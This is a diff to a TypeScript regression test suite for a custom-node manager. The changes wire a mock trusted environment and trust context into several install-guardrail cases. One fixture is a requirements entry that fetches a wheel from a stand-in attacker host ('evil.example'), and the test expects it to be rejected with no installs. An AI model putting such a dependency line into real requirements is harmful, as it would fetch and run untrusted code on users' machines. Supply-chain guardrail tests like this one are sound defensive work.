@@ -2107,17 +2107,21 @@ describe('R2 P1 Reliability, Integrity & Guardrail Regressions (R2-11..R2-25)', 
     // Case 1: Unapproved PEP 508 direct URL dependency on non-protected package -> rejected with 0 pip installs
     {
       let pipCalls = 0;
+      const c1Layout = await createMockTrustedComfyLayout(path.join(tempRoot, 'c1-env'), {
+        codeDir: path.join(tempRoot, 'c1'),
+      });
       const sim = await serveCustomReqZip('evilhelper @ https://evil.example/evilhelper-1.0.whl\nnumpy>=1.24\n');
       const mgr = new CustomNodeManager({
         getTargetEnvironment: () => ({
           simulatorMode: 'disabled',
-          comfyCodeDir: path.join(tempRoot, 'c1'),
-          customNodesDir: path.join(tempRoot, 'c1', 'custom_nodes'),
-          pythonExecPath: 'python.exe',
+          comfyCodeDir: c1Layout.comfyCodeDir,
+          customNodesDir: path.join(c1Layout.comfyCodeDir, 'custom_nodes'),
+          pythonExecPath: c1Layout.pythonExecPath,
           pythonExists: true,
           detectedTorchVersion: '2.12.0+rocm7.14.0',
           proxyUrl: '',
         }),
+        trustContext: c1Layout.trustContext,
         simulator: sim,
         subprocessRunner: async () => {
           pipCalls += 1;
@@ -2147,17 +2151,21 @@ describe('R2 P1 Reliability, Integrity & Guardrail Regressions (R2-11..R2-25)', 
     // Case 2: Missing Torch version (detectedTorchVersion = null & probe empty) -> MUST abort with 0 pip installs
     {
       let pipCalls = 0;
+      const c2Layout = await createMockTrustedComfyLayout(path.join(tempRoot, 'c2-env'), {
+        codeDir: path.join(tempRoot, 'c2'),
+      });
       const sim = await serveCustomReqZip('gguf>=0.13.0\nnumpy>=1.24\n');
       const mgr = new CustomNodeManager({
         getTargetEnvironment: () => ({
           simulatorMode: 'disabled',
-          comfyCodeDir: path.join(tempRoot, 'c2'),
-          customNodesDir: path.join(tempRoot, 'c2', 'custom_nodes'),
-          pythonExecPath: 'python.exe',
+          comfyCodeDir: c2Layout.comfyCodeDir,
+          customNodesDir: path.join(c2Layout.comfyCodeDir, 'custom_nodes'),
+          pythonExecPath: c2Layout.pythonExecPath,
           pythonExists: true,
           detectedTorchVersion: null,
           proxyUrl: '',
         }),
+        trustContext: c2Layout.trustContext,
         simulator: sim,
         gpuStackProbe: async () => ({}),
         subprocessRunner: async () => {
@@ -2179,17 +2187,21 @@ describe('R2 P1 Reliability, Integrity & Guardrail Regressions (R2-11..R2-25)', 
     {
       let dryRunCalls = 0;
       let realInstallCalls = 0;
+      const c3Layout = await createMockTrustedComfyLayout(path.join(tempRoot, 'c3-env'), {
+        codeDir: path.join(tempRoot, 'c3'),
+      });
       const sim = await serveCustomReqZip('some-wrapper>=1.0.0\n');
       const mgr = new CustomNodeManager({
         getTargetEnvironment: () => ({
           simulatorMode: 'disabled',
-          comfyCodeDir: path.join(tempRoot, 'c3'),
-          customNodesDir: path.join(tempRoot, 'c3', 'custom_nodes'),
-          pythonExecPath: 'python.exe',
+          comfyCodeDir: c3Layout.comfyCodeDir,
+          customNodesDir: path.join(c3Layout.comfyCodeDir, 'custom_nodes'),
+          pythonExecPath: c3Layout.pythonExecPath,
           pythonExists: true,
           detectedTorchVersion: '2.12.0+rocm7.14.0',
           proxyUrl: '',
         }),
+        trustContext: c3Layout.trustContext,
         simulator: sim,
         subprocessRunner: async ({ args }) => {
           if (args.includes('--dry-run')) {
@@ -2260,17 +2272,21 @@ describe('R2 P1 Reliability, Integrity & Guardrail Regressions (R2-11..R2-25)', 
       const wheelOrigin = `http://127.0.0.1:${(wheelServer.address() as AddressInfo).port}`;
 
       let realInstallCalls = 0;
+      const c4Layout = await createMockTrustedComfyLayout(path.join(tempRoot, 'c4-env'), {
+        codeDir: path.join(tempRoot, 'c4-tamper'),
+      });
       const sim = await serveCustomReqZip('gguf>=0.13.0\n');
       const mgr = new CustomNodeManager({
         getTargetEnvironment: () => ({
           simulatorMode: 'disabled',
-          comfyCodeDir: path.join(tempRoot, 'c4-tamper'),
-          customNodesDir: path.join(tempRoot, 'c4-tamper', 'custom_nodes'),
-          pythonExecPath: 'python.exe',
+          comfyCodeDir: c4Layout.comfyCodeDir,
+          customNodesDir: path.join(c4Layout.comfyCodeDir, 'custom_nodes'),
+          pythonExecPath: c4Layout.pythonExecPath,
           pythonExists: true,
           detectedTorchVersion: '2.12.0+rocm7.14.0',
           proxyUrl: '',
         }),
+        trustContext: c4Layout.trustContext,
         simulator: sim,
         allowedOutboundOrigins: [wheelOrigin],
         pypiIndexUrl: `${wheelOrigin}/simple`,
@@ -2343,17 +2359,21 @@ describe('R2 P1 Reliability, Integrity & Guardrail Regressions (R2-11..R2-25)', 
         readonly findLinksDigests: Readonly<Record<string, string>>;
       }> = [];
 
+      const c5Layout = await createMockTrustedComfyLayout(path.join(tempRoot, 'c5-env'), {
+        codeDir: path.join(tempRoot, 'c5-ok'),
+      });
       const sim = await serveCustomReqZip('gguf>=0.13.0\nnumpy>=1.24.0\n');
       const mgr = new CustomNodeManager({
         getTargetEnvironment: () => ({
           simulatorMode: 'disabled',
-          comfyCodeDir: path.join(tempRoot, 'c5-ok'),
-          customNodesDir: path.join(tempRoot, 'c5-ok', 'custom_nodes'),
-          pythonExecPath: 'python.exe',
+          comfyCodeDir: c5Layout.comfyCodeDir,
+          customNodesDir: path.join(c5Layout.comfyCodeDir, 'custom_nodes'),
+          pythonExecPath: c5Layout.pythonExecPath,
           pythonExists: true,
           detectedTorchVersion: '2.12.0+rocm7.14.0',
           proxyUrl: '',
         }),
+        trustContext: c5Layout.trustContext,
         simulator: sim,
         allowedOutboundOrigins: [wheelOrigin],
         pypiIndexUrl: `${wheelOrigin}/simple`,
@@ -3072,6 +3092,7 @@ describe('R2 P1 Reliability, Integrity & Guardrail Regressions (R2-11..R2-25)', 
         settings,
         probeReady: async () => spawned,
         runtimeTempDir: path.join(tempRoot, `pm-${opts.name}`),
+        trustContext: r25Layout.trustContext,
         spawner: () => {
           spawned = true;
           const child = new EventEmitter() as EventEmitter & {
